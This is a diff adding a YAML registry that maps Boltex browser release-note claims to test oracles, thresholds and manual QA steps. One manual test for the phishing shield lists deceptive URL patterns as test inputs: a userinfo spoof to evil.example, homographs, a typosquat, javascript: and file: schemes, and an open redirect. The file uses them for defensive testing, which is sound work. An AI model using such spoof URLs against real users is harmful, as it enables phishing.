@@ -1,0 +1,1209 @@
+# Hand-curated claim registry for Boltex release notes.
+#
+# One entry per claim that claims/extract.py finds in releases/<v>/NOTES.md (the slug must
+# match). tests/claims/test_registry.py fails if a curated release has a claim without an
+# entry, or an entry whose quote is not an exact substring of the notes.
+#
+# Fields
+#   slug, release       identity; the result check id is claims.<release>.<slug>
+#   quote               short, exact words from the notes that the oracle tests
+#   category            security | privacy/egress | performance | UI/visual | compatibility |
+#                       upgrade | accessibility | extension | other
+#   testable_by         automated checks. Each item:
+#                         check:     a check id or glob over ids in results/<v>/*.json
+#                                    (e.g. masking.airgap.*), or static.<name> for a check in
+#                                    claims/static_checks.py that runs on published artifacts
+#                         platforms: result platforms that must all report (optional)
+#                         compare:   comparative oracle against the previous release
+#                                    {metric, direction: lower|higher, min_change_pct}
+#                         params:    arguments for a static check
+#                         label:     short name when the same check appears twice
+#   oracle              what pass means, concretely and measurably
+#   rationale           why the threshold is what it is (when there is one)
+#   covers              full | partial. partial caps the status at "partly" even when every
+#                       automated item passes: the rest needs a person or cannot be tested.
+#   rollup              true for a lead-in bullet whose sub-bullets carry the claims; its
+#                       status is computed from its children (plus its own testable_by)
+#   manual              {steps: [...], pass: "..."} for a person. A person records the outcome
+#                       with `uv run python -m claims.record`, which the evaluator then uses.
+#   not_testable        reason a part (or all) of the claim cannot be checked black-box
+#   proposed_checks     ids in testable_by that no suite produces yet (listed in the README)
+#
+# Platforms: linux-x86_64, darwin-aarch64, windows-x86_64 (the three matrix runners).
+#
+# Fixture rule for manual steps: only fake, locally generated data and reserved names
+# (example.com, *.test, 192.0.2.0/24, 203.0.113.0/24). Never a real secret or a real account.
+
+claims:
+
+# ============================================================================ 1.0.10
+
+- release: "1.0.10"
+  slug: boltex-signed-security-and-filter-pack
+  category: privacy/egress
+  quote: "checks every link locally in memory. Your URLs and browsing history never leave your machine."
+  testable_by:
+    - check: masking.egress.url-lookups
+  proposed_checks: [masking.egress.url-lookups]
+  oracle: >-
+    On a fresh install with packet capture on the runner, opening 25 canary URLs (random
+    labels under a reserved .test domain mapped to a local web server) in Boltex Browser
+    and typing them in the Launcher causes no DNS query and no TLS SNI for any host other
+    than the canary hosts and the pack update host, and no captured request line or query
+    string contains a canary label.
+  covers: partial
+  manual:
+    steps:
+      - "Settings > Desktop App > Boltex browser > Ad & tracker blocker: note the Signed Security & Filter Pack status row (version, date)."
+      - "Press Update lists now with packet capture running; note every host contacted."
+    pass: "The status row shows a pack version and date, and the update contacts only the documented pack host(s)."
+  not_testable: >-
+    The 35,000-domain snapshot size and contents are internal (the list is not published), and
+    tampering with a signed runtime update would need a man-in-the-middle on Sparcle's update host.
+
+- release: "1.0.10"
+  slug: live-warnings-while-typing-and-before-navigation
+  category: security
+  quote: "Shows an inline warning banner while typing, blocks navigation with a clear confirmation dialog defaulting to the safe option"
+  testable_by: []
+  oracle: >-
+    For 8 spoof patterns typed into both the Boltex Browser address bar and the Launcher (16
+    cells), every cell shows the inline warning while typing, and pressing Enter shows the
+    confirmation dialog with the safe option focused.
+  covers: full
+  manual:
+    steps:
+      - "Use only reserved names: IDN homograph (xn--pple-43d.com style), mixed-script label, userinfo spoof https://paypal.com@evil.example, Punycode brand spoof, typosquat paypa1.example, raw public IP login http://203.0.113.7/login, dangerous scheme (file:///C:/x.exe or javascript:), open redirect https://example.com/redirect?url=https://evil.example."
+      - "Type each into the address bar, then into the Launcher. Record warn / no warn per cell."
+      - "Press Enter on each: record whether the dialog appears and which button has focus. Press Enter again: navigation must not happen."
+      - "Use the explicit override once and the in-tab one-click escape once; record both."
+    pass: "16 of 16 cells warn while typing; every Enter shows the dialog with the safe option focused; override and escape both work."
+
+- release: "1.0.10"
+  slug: clear-homograph-breakdown-in-launcher
+  category: UI/visual
+  quote: "see the spoofed characters, the actual destination host, and clear actions to open the real site or copy the clean plain URL"
+  testable_by: []
+  oracle: The Launcher preview for a look-alike URL shows the spoofed characters marked, the Punycode host, and both actions.
+  covers: full
+  manual:
+    steps:
+      - "Paste https://аpple.example (the first letter is Cyrillic U+0430) into the Launcher."
+      - "Screenshot the preview."
+    pass: "The preview marks the Cyrillic character, shows the real xn-- host, and offers Open real site and Copy clean URL; Copy puts the plain ASCII-safe URL on the clipboard."
+
+- release: "1.0.10"
+  slug: default-on-controls-in-settings
+  category: security
+  quote: "Adds an **Offline threat & phishing shield** toggle (default on)"
+  testable_by: []
+  oracle: On a fresh profile the toggle is on, the pack status row and Update lists now button exist at the stated path, and with outbound traffic blocked the shield still flags a known look-alike.
+  covers: full
+  manual:
+    steps:
+      - "Fresh profile, no settings changed: open Settings > Desktop App > Boltex browser > Ad & tracker blocker."
+      - "Record the toggle state, the status row text, and press Update lists now."
+      - "Block outbound traffic at the host firewall, restart Boltex, wait 10 minutes, and type a look-alike URL from the live-warnings list."
+    pass: "Toggle on by default; status row and button present; with outbound blocked there are no refresh error dialogs and the look-alike still warns."
+
+- release: "1.0.10"
+  slug: major-local-database-disk-savings
+  category: performance
+  quote: "Drops a redundant background index, bounds per-session growth caps, and adds safe automatic bloat reclamation"
+  testable_by: []
+  oracle: >-
+    After the same scripted workload on 1.0.9 and 1.0.10 (same machine, fresh profiles), the
+    local database directory of 1.0.10 is at least 10% smaller, and after 24 hours idle it has
+    grown by less than 5% of its size.
+  rationale: >-
+    The notes say "major" savings; 10% is a conservative floor for "major" on an identical
+    workload. The 5% idle-growth bound tests "prevent runaway disk growth".
+  covers: full
+  manual:
+    steps:
+      - "Install 1.0.9 on a clean VM, import the same fixture set (500 generated notes, 200 clips), quit, and record the size of the app data directory's database folder (du -sk)."
+      - "Repeat on a second clean VM with 1.0.10."
+      - "Leave 1.0.10 running idle 24 hours; record the size again."
+    pass: "1.0.10 at least 10% smaller than 1.0.9 for the same workload, and under 5% growth over 24 hours idle."
+
+- release: "1.0.10"
+  slug: lower-idle-memory-and-zero-background-leaks
+  category: performance
+  quote: "unloads them automatically after 2 minutes of idle time, removes eager boot warmup"
+  testable_by:
+    - check: matrix.idle.ram
+      platforms: [linux-x86_64, darwin-aarch64, windows-x86_64]
+      compare: {metric: idle_rss_mb_mean, direction: lower, min_change_pct: 5}
+  oracle: >-
+    On each platform, idle RSS mean (all Boltex processes summed) of 1.0.10 is at least 5%
+    below 1.0.9, measured by the matrix suite on the same runner type. A smaller reduction is
+    reported as partly; no reduction or an increase is a failure.
+  rationale: >-
+    "Dramatically reduces idle RAM" would mean far more than 5%. 5% is the floor below which a
+    difference between two single runs on shared CI runners is not convincing. Replace it with
+    the measured run-to-run spread once the matrix suite has repeated runs of one version.
+  covers: partial
+  manual:
+    steps:
+      - "Run one Launcher search that uses the vision or text-search model, then leave Boltex idle."
+      - "Sample total RSS every 10 seconds for 5 minutes."
+      - "For the leak part: sample total RSS every minute for 2 hours idle."
+    pass: "RSS drops visibly within about 2 to 3 minutes after the search (model unload), and the 2-hour idle RSS slope is under 1 MB per hour."
+
+- release: "1.0.10"
+  slug: lower-idle-cpu
+  category: performance
+  quote: "Buckets non-urgent relative timestamps to a 60-second cadence instead of repainting every second"
+  testable_by:
+    - check: matrix.idle.cpu
+      platforms: [linux-x86_64, darwin-aarch64, windows-x86_64]
+      compare: {metric: idle_cpu_pct_mean, direction: lower, min_change_pct: 10}
+  oracle: On each platform, idle CPU mean of 1.0.10 is at least 10% (relative) below 1.0.9 on the same runner type.
+  rationale: >-
+    Idle CPU on a runner is small (often well under 1% of one core), so relative noise is
+    larger than for RSS; a 10% relative floor avoids calling noise an improvement.
+  covers: full
+
+- release: "1.0.10"
+  slug: quieter-cleaner-logs
+  category: privacy/egress
+  quote: "strips sensitive payload fields from structured diagnostics"
+  testable_by:
+    - check: masking.logs.secrets
+  proposed_checks: [masking.logs.secrets]
+  oracle: >-
+    After the masking corpus run, none of the generated fake secrets appears in any file
+    under Boltex's log and diagnostics directories (exact and base64 forms).
+  covers: partial
+  manual:
+    steps:
+      - "Leave 1.0.9 and 1.0.10 idle 10 minutes each on the same machine with default log level."
+      - "Record the bytes written to the log directory in that window."
+    pass: "1.0.10 writes fewer log bytes at idle than 1.0.9."
+
+- release: "1.0.10"
+  slug: smaller-macos-downloads-and-leaner-release-builds
+  category: performance
+  quote: "Moves macOS installers to native Apple LZMA compression and removes unused runtime weight from default Apple Silicon builds"
+  testable_by:
+    - check: static.installer-size-delta
+      label: dmg-smaller
+      params: {platforms: [darwin-aarch64, darwin-x86_64], formats: [dmg], min_reduction_pct: 5}
+    - check: static.dmg-compression
+      params: {expect: lzma, min_share: 0.95}
+    - check: static.installer-size-delta
+      label: apple-silicon-payload-smaller
+      params: {platforms: [darwin-aarch64], formats: [pkg, app.tar.gz], min_reduction_pct: 1}
+  oracle: >-
+    Both macOS .dmg files are at least 5% smaller than in 1.0.9; at least 95% of each .dmg's
+    compressed bytes are in UDIF LZMA (ULMO) blocks; the Apple Silicon .pkg and updater
+    bundle (whose compression did not change) are at least 1% smaller, which is the
+    "removed runtime weight".
+  rationale: >-
+    Asset sizes are exact bytes, so there is no measurement noise. The 1% floor for the
+    payload check excludes ordinary build-to-build drift: the x86_64 updater bundle, which the
+    notes do not claim changed, moved +0.28% between 1.0.9 and 1.0.10.
+  covers: full
+  not_testable: "\"optimizing compression for bundled web assets\" is a build detail; only its effect on size is visible."
+
+- release: "1.0.10"
+  slug: 60fps-zen-and-mode-transitions
+  category: UI/visual
+  quote: "Eliminates geometry jitter when switching between Zen and Full modes"
+  testable_by: []
+  oracle: In a 60 fps capture of 10 Zen to Full and 10 Full to Zen transitions, the window frame never moves backwards between consecutive frames and no transition drops more than 2 frames.
+  covers: full
+  manual:
+    steps:
+      - "macOS, external 60 Hz display or built-in at 60 Hz: record the screen at 60 fps (QuickTime or ffmpeg avfoundation)."
+      - "Toggle Zen and Full 10 times each way, 2 seconds apart."
+      - "Step through frames (ffmpeg -vf select or a frame viewer); for each transition note any frame where the window edge moves against the direction of the animation, and count repeated frames."
+    pass: "0 backward moves, at most 2 repeated frames per transition, and the Zen rim stays visible on a dark backdrop."
+
+- release: "1.0.10"
+  slug: refined-quiet-view-and-center-search-bar
+  category: UI/visual
+  quote: "Adds a taller, bolder center search bar above the Zen Tab, centers Zen vertically across transitions"
+  testable_by: []
+  oracle: Quiet View shows the center search bar above the Zen Tab, Zen stays vertically centered across transitions, weather is gone, the three shared toggles exist, and Enter and Tab behave the same on launcher queries.
+  covers: full
+  manual:
+    steps:
+      - "Open Quiet View; screenshot. Check: no weather widget, toggles for clock, quick actions, local answers."
+      - "Toggle Zen and Full 5 times; check the Zen block's vertical center stays within 2 px (screenshot measurement)."
+      - "Hover each control (tooltips present); type a query and press Tab then Enter; compare with pressing Enter directly."
+    pass: "All checks hold."
+
+- release: "1.0.10"
+  slug: inline-tab-folders-with-zero-shift
+  category: UI/visual
+  quote: "zero horizontal shift on adjacent tab titles when switching tabs"
+  testable_by: []
+  oracle: Switching between tabs inside and outside a folder moves no adjacent tab title by even 1 px.
+  covers: full
+  manual:
+    steps:
+      - "Create a folder with 3 tabs plus 2 standalone tabs."
+      - "Screenshot the tab strip, switch tabs 5 times, screenshot after each switch."
+      - "Diff the screenshots (x position of each title's first glyph)."
+    pass: "0 px shift for every adjacent title; standalone and Personal tabs look unchanged from 1.0.9."
+
+- release: "1.0.10"
+  slug: responsive-toolbar-labels-and-unique-profile-colors
+  category: UI/visual
+  quote: "Work, Staging, and custom profiles each wear a distinct top accent bar"
+  testable_by: []
+  oracle: At a standard laptop width the toolbar shows icon plus label; the shields pill shows icon plus count; Work, Staging and a custom profile each have a different accent color.
+  covers: full
+  manual:
+    steps:
+      - "Resize the window to 1280, 1440 and 1920 px wide; screenshot the toolbar at each width."
+      - "Create Work, Staging and one custom profile; sample the accent bar color of each (pixel picker)."
+    pass: "Icon-plus-label stage appears at 1440 px; shields pill is icon plus count with the breakdown on hover; the three accent colors are distinct."
+
+- release: "1.0.10"
+  slug: always-wide-address-bar
+  category: UI/visual
+  quote: "Keeps the address bar spacious while right-side browser actions gracefully step down to compact icons"
+  testable_by: []
+  oracle: As the window narrows, right-side actions collapse to icons before the address bar shrinks.
+  covers: full
+  manual:
+    steps:
+      - "Narrow the window from 1920 px to 900 px in 100 px steps; screenshot each step."
+      - "Measure the address bar width at each step."
+    pass: "The address bar keeps its width until every right-side action is already icon-only."
+
+- release: "1.0.10"
+  slug: page-zoom-vs-app-zoom
+  category: UI/visual
+  quote: "zooms only the active page (tracked per tab) instead of resizing the Boltex app frame"
+  testable_by: []
+  oracle: Zoom keys on a webpage change only that tab's zoom, the level is remembered per tab, and outside a webpage the same keys still scale Boltex.
+  covers: full
+  manual:
+    steps:
+      - "Open two tabs with https://example.com. In tab 1 press Cmd/Ctrl + three times."
+      - "Switch to tab 2: it must be at 100%. Switch back: tab 1 still zoomed. Toolbar and sidebar must not have changed size."
+      - "Focus a non-web surface (Launcher) and press Cmd/Ctrl +: the app scales."
+      - "Press Cmd/Ctrl 0 in tab 1: page resets."
+    pass: "All four observations hold on macOS and on Windows or Linux."
+
+- release: "1.0.10"
+  slug: one-click-ethical-browser-switch-and-address-bar-history
+  category: privacy/egress
+  quote: "without opening live tabs or touching cookies, sessions, or browser password databases"
+  testable_by: []
+  oracle: During an import of bookmarks, history and open tabs from a seeded Chrome profile, Boltex opens none of the profile's Cookies, Login Data or session files, and imported history appears in address bar autocomplete.
+  covers: full
+  manual:
+    steps:
+      - "Create a throwaway Chrome profile with 10 bookmarks, 20 history entries and 3 open tabs (example.com pages only); quit Chrome."
+      - "Start file-access tracing on the profile folder (macOS: sudo fs_usage -w -f filesys | grep <profile path>; Linux: inotifywait -m -r <profile>)."
+      - "Run the Switch Wizard with bookmarks, history and open tabs checked."
+      - "Type a history-only host in the Boltex address bar."
+    pass: "Trace shows reads of Bookmarks, History and session-list files only, never Cookies, Login Data or Web Data; the dated bookmark folder exists; no live tab opened; the history host autocompletes."
+
+- release: "1.0.10"
+  slug: visible-mid-turn-message-queueing
+  category: other
+  quote: "Sending a message while an agent is busy now queues visibly in the thread"
+  testable_by: []
+  oracle: A message sent mid-turn appears as queued with wait and cancel-and-send options, and reload shows no duplicate user bubble.
+  covers: full
+  manual:
+    steps:
+      - "Needs an AI provider configured (local model or a test key the tester owns)."
+      - "Start a long agent turn; send a second message; screenshot the queued state."
+      - "Choose wait once and cancel-and-dispatch once; reload the thread after each."
+    pass: "Queued state is visible, both options work, agent mode stays sticky, and no duplicate bubble after reload."
+
+- release: "1.0.10"
+  slug: command-mode-and-notes-editor-fixes
+  category: UI/visual
+  quote: "Raises Command Mode outlines and hint badges above the Notes Editor overlay"
+  testable_by: []
+  oracle: With the Notes Editor open, Command Mode outlines and hints draw above it, the Off pill stays visible during Find and Go-To, and controls stay clickable with a modal open.
+  covers: full
+  manual:
+    steps:
+      - "Open the Notes Editor, enter Command Mode; screenshot."
+      - "Open Find, then Go-To; check the Off pill each time and click it."
+      - "Open a modal dialog from Command Mode and try every top-layer control."
+    pass: "Outlines and badges visible above the editor; Off pill visible and working; no control turns inert."
+
+- release: "1.0.10"
+  slug: always-on-home-node-and-remote-server-resilience
+  category: other
+  quote: "improves Linux systemd idle-inhibit teardown to stop orphan child processes"
+  testable_by:
+    - check: matrix.daemon.*
+      platforms: [linux-x86_64]
+  oracle: >-
+    On Linux, after enabling and then stopping Always-On Home Node (or quitting Boltex), no
+    systemd-inhibit or other child process of Boltex remains, and `systemd-inhibit --list`
+    shows no Boltex lock.
+  covers: partial
+  manual:
+    steps:
+      - "Start Boltex with the network unplugged (or the firewall blocking outbound), then restore the network after 30 seconds."
+    pass: "The remote server reconnects on its own within 2 minutes without a restart."
+  not_testable: "Device-only config locking and watcher loop generations are internal; SSO auth challenges on health probes need an SSO-protected remote server."
+
+- release: "1.0.10"
+  slug: strictly-enterprise-only-posture-integrations
+  category: privacy/egress
+  quote: "Unmanaged and free desktop installations remain a pure inert no-op with zero network or traffic impact."
+  testable_by:
+    - check: masking.egress.idle
+      platforms: [linux-x86_64, darwin-aarch64, windows-x86_64]
+  proposed_checks: [masking.egress.idle]
+  oracle: >-
+    An unmanaged install left idle 10 minutes with packet capture makes no connection to an
+    EDR or SIEM vendor host (CrowdStrike, SentinelOne, Microsoft Defender, Santa sync, OCSF
+    collectors) and writes no OCSF event files; every destination it does contact is listed
+    in the evidence.
+  covers: partial
+  manual:
+    steps:
+      - "Needs an Enterprise tenant: build a trust pack for each named EDR and verify an offline Santa attestation."
+    pass: "Each builder produces a pack; the Santa attestation verifies offline with networking off."
+  not_testable: "The Enterprise builders need a managed Enterprise install, which this gate does not have."
+
+- release: "1.0.10"
+  slug: policy-redirect-and-local-link-hardening
+  category: security
+  quote: "loops percent-decoding to fixpoint when validating local deep links"
+  testable_by: []
+  oracle: "-"
+  covers: partial
+  not_testable: >-
+    Cedar policy rules, redirect secret checks, mutual TLS header handling and SMS code
+    matching are internal or server-side. Fuzzing local deep links with nested
+    percent-encoding is possible black-box, but it is security testing that belongs in a
+    coordinated private pass, not a public release gate.
+
+- release: "1.0.10"
+  slug: packaging-and-release-guard-fixes
+  category: compatibility
+  quote: "Fixes macOS bash 3.2 unbound array expansions and top-level scope issues in DMG packaging and notarization finalization scripts"
+  testable_by:
+    - check: integrity.notarization.*
+    - check: integrity.codesign.darwin-*
+  oracle: The shipped macOS .dmg and .pkg are notarized and stapled, and the app inside is signed by the release Team ID (the visible result of the fixed finalization scripts).
+  covers: partial
+  not_testable: "The packaging scripts themselves are not published, so the fix can only be judged by its output."
+
+- release: "1.0.10"
+  slug: additional-security-hardening
+  category: security
+  quote: "Hardens settings file write locking during enterprise server URL updates, firewall diff-apply protections"
+  testable_by: []
+  oracle: "-"
+  covers: partial
+  not_testable: >-
+    Settings write locking, firewall diff-apply, LAN coordinator fingerprints and admin MCP
+    catalog guards are internal. WebRTC farbling could be observed on a local test page
+    that lists ICE candidates, but what counts as correct farbling is not specified.
+
+- release: "1.0.10"
+  slug: upgrade-in-place
+  category: upgrade
+  quote: "Update in place from `1.0.9` on macOS, Windows, and Linux. All local Vault data, settings, and connected accounts carry over unchanged."
+  testable_by:
+    - check: matrix.upgrade.data-survives
+      platforms: [linux-x86_64, darwin-aarch64, windows-x86_64]
+    - check: static.updater-manifests-current
+  oracle: >-
+    On each platform: install 1.0.9, seed fixture Vault items and settings, update in place
+    to 1.0.10, and every seeded item and setting reads back identical. Statically, every
+    latest-enterprise-<platform>.json names 1.0.10, points at an asset of this release and
+    carries the exact .sig published next to it.
+  covers: partial
+  manual:
+    steps:
+      - "Connected accounts need real sign-ins, which the gate never does: a person signs a test account in on 1.0.9, updates, and checks it is still connected."
+    pass: "The account is still connected after the update without signing in again."
+
+# ============================================================================ 1.0.11
+
+- release: "1.0.11"
+  slug: zero-loss-tab-sleep-and-restore-across-macos-windows
+  category: compatibility
+  quote: "Windows and Linux now match macOS with full form-draft and scroll-position preservation on wake."
+  testable_by: []
+  oracle: On each OS, a sleeping tab keeps its form draft and scroll position on wake, and protected tabs (localhost dev server, a page with unsaved work, a live media page) are never reloaded.
+  covers: full
+  manual:
+    steps:
+      - "Serve a local page on 127.0.0.1:5173 with a long form; type into 3 fields, scroll to 60%."
+      - "Open 15 other tabs and wait for idle tab management (or lower its timeout in Settings)."
+      - "Return to the form tab: check field values and scroll position; check the dev server log for a reload request."
+      - "Repeat on macOS, Windows and Linux."
+    pass: "Drafts and scroll kept on all three OSes; the dev server sees no second request for the protected tab."
+
+- release: "1.0.11"
+  slug: reopen-closed-tabs-in-their-exact-position
+  category: UI/visual
+  quote: "restores closed tabs right back to their original tab position while respecting pinned tabs"
+  testable_by: []
+  oracle: Reopening closed tabs puts each back at its original index (after pinned tabs) with its container and tab group.
+  covers: full
+  manual:
+    steps:
+      - "Pin 2 tabs; open 6 more, put tabs 4 and 5 in a group and tab 6 in a Work container."
+      - "Close tabs 3, 5 and 6; press Cmd/Ctrl+Shift+T three times."
+    pass: "Each tab returns to its old index, tab 5 rejoins its group, tab 6 is back in Work."
+
+- release: "1.0.11"
+  slug: better-real-site-and-video-meeting-compatibility
+  category: compatibility
+  quote: "Better real-site and video meeting compatibility"
+  rollup: true
+  testable_by: []
+  oracle: Rolled up from its four sub-claims.
+  covers: full
+
+- release: "1.0.11"
+  slug: fixed-youtube-search-showing-youre-offline
+  category: compatibility
+  quote: "Fixed YouTube search showing \"You're offline\" on Windows when privacy and DLP protections are enabled."
+  testable_by: []
+  oracle: On Windows with privacy and DLP protections on, a YouTube search returns results.
+  covers: full
+  manual:
+    steps:
+      - "Windows, default privacy and DLP protections on. Open youtube.com, search for a common term 5 times."
+    pass: "Results load each time; no \"You're offline\" message."
+
+- release: "1.0.11"
+  slug: fixed-windows-camera-and-microphone-permission
+  category: compatibility
+  quote: "allowed same-origin HTTPS frames to request media permissions properly"
+  testable_by: []
+  oracle: On Windows, a camera and microphone request from a page and from a same-origin HTTPS iframe each shows a prompt that responds to Allow and Block.
+  covers: full
+  manual:
+    steps:
+      - "Windows with a virtual camera (OBS Virtual Camera) if no hardware camera."
+      - "Serve a local HTTPS test page that calls getUserMedia at top level and inside a same-origin iframe."
+      - "Click Allow once and Block once for each."
+    pass: "4 of 4 prompts respond and the page sees the matching result."
+
+- release: "1.0.11"
+  slug: improved-google-meet-zoom-web-figma
+  category: compatibility
+  quote: "Improved Google Meet, Zoom Web, Figma, and WebGL app compatibility"
+  testable_by: []
+  oracle: A WebGL test page renders, and Meet, Zoom Web and Figma load and keep their WebSocket connection for 5 minutes with DLP on.
+  covers: full
+  manual:
+    steps:
+      - "Open a WebGL 2 sample page (e.g. the Khronos WebGL conformance quick test) and record whether it renders."
+      - "Open Google Meet (test meeting), Zoom Web test page (zoom.us/test) and a public Figma community file, each for 5 minutes with DLP on."
+    pass: "WebGL renders; each site loads and stays connected (no reconnect banner) for 5 minutes."
+
+- release: "1.0.11"
+  slug: added-clear-per-tab-crash-and-load-failure
+  category: compatibility
+  quote: "Added clear, per-tab crash and load-failure recovery pages (with Retry) across macOS, Windows, and Linux without blanking healthy Split View panes."
+  testable_by: []
+  oracle: A load failure shows a recovery page with Retry in that tab only; the other Split View pane keeps rendering.
+  covers: full
+  manual:
+    steps:
+      - "Open Split View: left https://example.com, right http://127.0.0.1:9/ (closed port)."
+      - "Check the right pane shows a recovery page with Retry; start a server on that port and press Retry."
+      - "Repeat on macOS, Windows and Linux."
+    pass: "Recovery page appears, Retry loads the page, and the left pane never blanks."
+
+- release: "1.0.11"
+  slug: first-run-new-tab-and-one-click-browser-switcher
+  category: UI/visual
+  quote: "First-time users see a quiet, dismissible overview"
+  testable_by: []
+  oracle: A fresh profile shows the overview once; it can be dismissed; Import from another browser stays in Customize Studio.
+  covers: full
+  manual:
+    steps:
+      - "Fresh profile: open the first New Tab; screenshot; dismiss; open another New Tab."
+      - "Open Customize Studio and find Import from another browser."
+    pass: "Overview shown once, gone after dismiss, import entry present."
+
+- release: "1.0.11"
+  slug: smoother-launch-hover-and-rendering-polish
+  category: UI/visual
+  quote: "Smoother launch, hover, and rendering polish"
+  rollup: true
+  testable_by: []
+  oracle: Rolled up from its three sub-claims.
+  covers: full
+
+- release: "1.0.11"
+  slug: replaced-the-brief-blank-startup-flash
+  category: UI/visual
+  quote: "Replaced the brief blank startup flash in Light and Dark themes"
+  testable_by: []
+  oracle: In a 60 fps capture of 5 cold starts per theme, no frame after the window appears is a uniform blank fill.
+  covers: full
+  manual:
+    steps:
+      - "Record at 60 fps; cold start Boltex 5 times in Light and 5 times in Dark."
+      - "For each start, inspect frames from window appearance to first content."
+    pass: "0 uniform white or black frames in 10 starts; the embossed backdrop is visible instead."
+
+- release: "1.0.11"
+  slug: shared-toolbar-tooltips-now-use-a-gentle
+  category: UI/visual
+  quote: "gentle 360 ms hover dwell (60 ms across adjacent buttons, instant for keyboard focus)"
+  testable_by: []
+  oracle: Tooltip appears 360 ms (plus or minus 2 frames at 60 fps) after hover starts, 60 ms when moving to an adjacent button, and on the same frame for keyboard focus.
+  covers: full
+  manual:
+    steps:
+      - "Record at 60 fps. Hover a toolbar button from outside the toolbar (10 times), move to the adjacent button (10 times), Tab onto a button (10 times)."
+      - "Count frames from cursor arrival (or focus ring) to tooltip first visible."
+    pass: "Median 20 to 23 frames, 3 to 5 frames, and 0 to 1 frame for the three cases."
+
+- release: "1.0.11"
+  slug: improved-webkit-sharpness-reduced-unnecessary
+  category: UI/visual
+  quote: "eliminated focus theft during Split View divider dragging and window resizing"
+  testable_by: []
+  oracle: Dragging the Split View divider or resizing the window never moves keyboard focus away from the focused text field.
+  covers: partial
+  manual:
+    steps:
+      - "Focus a text field in the left pane, drag the divider 10 times, then resize the window 10 times; type a character after each."
+    pass: "Every typed character lands in the original field."
+  not_testable: "\"Sharpness\" and \"unnecessary glass repainting\" have no published measure."
+
+- release: "1.0.11"
+  slug: keyboard-split-view-and-container-fixes
+  category: accessibility
+  quote: "kept essential browser shortcuts (`Cmd+W`, `Cmd+L`, `Cmd+T`, `Cmd+1..9`, `Ctrl+Tab`) working inside embedded frames and popup windows"
+  testable_by: []
+  oracle: Each listed shortcut works with focus inside an iframe and inside a popup window; Cmd/Ctrl+Shift+N opens a Private tab; container assignments survive a restart.
+  covers: full
+  manual:
+    steps:
+      - "Open a page with a focused iframe input; press each of Cmd+W, Cmd+L, Cmd+T, Cmd+1, Cmd+9, Ctrl+Tab (Ctrl on Windows and Linux)."
+      - "Repeat inside a popup window opened by window.open."
+      - "Press Cmd/Ctrl+Shift+N. Assign a tab to Work, restart Boltex, check it."
+    pass: "12 of 12 shortcut cells work; Private tab opens; container kept."
+
+- release: "1.0.11"
+  slug: one-unified-dialog-everywhere
+  category: UI/visual
+  quote: "reachable from the footer, `Cmd+Opt+.` / `Ctrl+Alt+.`, browser toolbar, and system tray"
+  testable_by: []
+  oracle: The same Device Handoff dialog opens from all four entry points.
+  covers: full
+  manual:
+    steps:
+      - "Open the dialog from the footer, the shortcut, the browser toolbar and the tray; screenshot each."
+    pass: "4 of 4 open the same dialog (same tabs and controls)."
+
+- release: "1.0.11"
+  slug: clear-limits-and-drag-and-drop
+  category: other
+  quote: "Share up to **2.9 KB** offline via QR code, or send and receive up to **64 KB**"
+  testable_by: []
+  oracle: QR accepts a 2,900-byte text and clearly rejects 3,000 bytes; send accepts 65,536 bytes and rejects 65,537 bytes and any binary file, with a clear message.
+  covers: full
+  manual:
+    steps:
+      - "QR: generate texts of exactly 2,900 and 3,000 ASCII bytes; try each."
+      - "Send (needs two linked test devices): files of 65,536 and 65,537 bytes, and a 1 KB PNG."
+      - "Include one fake secret in an accepted text and check DLP screening appears."
+    pass: "Boundaries behave as stated; rejections name the reason; DLP screening shows for the fake secret."
+
+- release: "1.0.11"
+  slug: on-demand-receive-and-cleaner-targeting
+  category: privacy/egress
+  quote: "Receive fetches only on demand (no automatic background polling on window focus)"
+  testable_by: []
+  oracle: Focusing and unfocusing the window 20 times causes zero requests to the handoff or sync endpoint; pressing Receive causes exactly one.
+  covers: partial
+  manual:
+    steps:
+      - "Needs Sync connected with a test account. Start packet capture (or the Egress Ledger in 1.0.12+)."
+      - "Focus and unfocus the Boltex window 20 times over 2 minutes; then press Receive once."
+    pass: "0 handoff fetches from focus changes, 1 from Receive."
+  not_testable: "Rate-limit back-off needs the server to return a rate limit, which we cannot cause politely."
+
+- release: "1.0.11"
+  slug: delete-browsing-data-works-reliably-with-open-tabs
+  category: privacy/egress
+  quote: "cleans non-default container cookies safely without wiping unrelated site data"
+  testable_by: []
+  oracle: With tabs open, clearing cookies for one site removes them in default and non-default containers and leaves other sites' data, and clears favicons and recently closed tabs.
+  covers: full
+  manual:
+    steps:
+      - "Serve two local sites (a.test, b.test via hosts file) that set cookies; open each in the default container and in Work."
+      - "Close one tab (for recently closed); keep the rest open. Delete Browsing Data for a.test."
+      - "Reload all tabs and inspect document.cookie; check the recently closed list and favicons."
+    pass: "a.test cookies gone in both containers; b.test cookies intact; favicons and recently closed cleared; no error."
+
+- release: "1.0.11"
+  slug: stronger-private-browsing-isolation
+  category: privacy/egress
+  quote: "Private tabs no longer appear in Downloads, Launcher search, Device Handoff, startup logs, saved media-permission files, or persisted tab groups."
+  testable_by: []
+  oracle: After a Private tab session with a unique canary host, the canary string appears in none of the six named places and in no file under the Boltex data directory.
+  covers: full
+  manual:
+    steps:
+      - "In a Private tab, open http://canary-<random>.test (hosts file to a local server), download a small file from it, grant camera permission, add the tab to a group."
+      - "Close the Private tab, quit and restart Boltex."
+      - "Check Downloads, Launcher search, Device Handoff; then grep -r the canary label in the Boltex data and log directories."
+    pass: "0 hits in the UI surfaces and 0 files containing the canary."
+
+- release: "1.0.11"
+  slug: safer-enterprise-ai-browser-automation
+  category: security
+  quote: "enforce strict caller verification and Windows Named Pipe permissions"
+  testable_by:
+    - check: matrix.daemon.*
+      platforms: [linux-x86_64, darwin-aarch64, windows-x86_64]
+  oracle: >-
+    The agent-connection socket (macOS and Linux) is owned by the user with mode 0600 or
+    stricter, and the Windows named pipe ACL grants access only to the current user and
+    SYSTEM. Results are marked sensitive.
+  covers: partial
+  manual:
+    steps:
+      - "Start a live AI browser automation session, open a consent prompt, and press Cmd/Ctrl+Shift+. while the prompt is open."
+      - "Press Hide View during a session and check the session keeps running."
+    pass: "The stop shortcut ends the session even during the prompt; Hide View does not stop it."
+  not_testable: "Enterprise policies and remote Lock and Wipe need an Enterprise tenant."
+
+- release: "1.0.11"
+  slug: stronger-web-and-mcp-protections
+  category: security
+  quote: "Tightened threat-intel update signature verification, notification permission origin validation"
+  testable_by: []
+  oracle: "-"
+  covers: partial
+  not_testable: >-
+    Threat-intel signature checks would need a forged update served on Sparcle's update path;
+    origin validation and automation-input scrubbing are internal. International link and
